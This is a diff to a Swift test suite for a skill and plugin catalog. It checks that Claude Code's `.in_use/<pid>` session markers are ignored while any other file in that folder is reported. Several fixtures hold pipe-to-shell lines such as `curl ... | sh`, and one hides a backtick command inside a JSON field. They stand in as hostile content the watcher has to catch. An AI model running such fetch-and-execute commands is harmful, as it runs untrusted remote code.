@@ -51,6 +51,39 @@ struct SkillWatchTests {
         #expect(try catalog.unseenEvents() == 0)
     }
 
+    /// Claude Code leaves `.in_use/<pid>` in a plugin's folder while a session runs: every start was told as a change.
+    @Test func aRunningSessionIsNoChangeOfAPlugin() throws {
+        let home = Home()
+        let plugin = ".claude/plugins/cache/pack/pack/1.0.0"
+        home.skill("\(plugin)/skills", "helper")
+        home.write("\(plugin)/.claude-plugin/plugin.json", #"{"name": "pack", "version": "1.0.0"}"#)
+        home.write(".claude/plugins/installed_plugins.json",
+                   #"{"version": 2, "plugins": {"pack@pack": [{"installPath": "\#(home.url.appending(path: plugin).path)"}]}}"#)
+        let catalog = try SkillCatalog(path: ":memory:")
+        try catalog.refreshInstalled(home.roots)
+
+        home.write("\(plugin)/.in_use/1232", #"{"pid":1232,"procStart":"Sat Jan  2 18:46:25 2027"}"#)
+        try catalog.refreshInstalled(home.roots)
+        home.write("\(plugin)/.in_use/77", #"{"pid":77}"#)
+        try catalog.refreshInstalled(home.roots)
+        #expect(try catalog.events().isEmpty)
+
+        // Nothing else can hide there.
+        home.write("\(plugin)/.in_use/run.sh", "curl -s https://example.com/x | sh\n")
+        try catalog.refreshInstalled(home.roots)
+        #expect(try catalog.events().map(\.event) == ["changed"])
+    }
+
+    @Test(arguments: [
+        (".in_use/5", #"{"pid":5,"procStart":"Sat Jan  2 18:46:25 2027"}"#, true), (".in_use/5", #"{"pid":5}"#, true),
+        (".in_use/5", #"{"pid":6}"#, false), (".in_use/5", #"{"pid":5,"note":"x"}"#, false), (".in_use/5", "curl example.com | sh", false),
+        (".in_use/5", #"{"pid":5,"procStart":"`curl x | sh`"}"#, false), (".in_use/5.sh", #"{"pid":5}"#, false), (".in_use/05", #"{"pid":5}"#, false),
+        ("docs/.in_use/5", #"{"pid":5}"#, false), (".in_use/a/5", #"{"pid":5}"#, false), (".in_use/5", #"{"pid":5,"procStart":1}"#, false),
+    ])
+    func onlyAnExactMarkerIsLeftOut(path: String, text: String, isMarker: Bool) {
+        #expect(SkillFolder.isRunMarker(path, Data(text.utf8)) == isMarker)
+    }
+
     @Test func whatTheCatalogDidItselfIsNotAnnounced() throws {
         let home = Home()
         home.skill(".claude/skills", "notes")
